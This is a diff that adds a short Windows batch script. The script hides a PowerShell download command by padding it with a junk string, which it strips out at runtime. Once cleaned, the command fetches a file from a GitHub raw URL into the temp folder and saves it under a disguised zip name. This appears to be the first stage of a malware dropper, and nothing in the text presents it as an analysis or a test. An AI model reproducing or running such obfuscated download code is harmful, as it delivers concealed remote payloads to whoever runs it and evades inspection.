@@ -1,0 +1,8 @@
+@echo off
+chcp 65001 >nul
+setlocal
+
+set "tm999pff=%TEMP%\tmpHaier2013.zip"
+set "coco=powe80973rshe80973ll -Com80973mand "Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12;Inv80973oke-RestMe80973thod -Uri 'ht80973tps://raw.githu80973busercontent.com/yejlove/aaa/main/ccc' -Ou80973tFi80973le '%tm999pff%'""
+
+call %coco:80973=% 
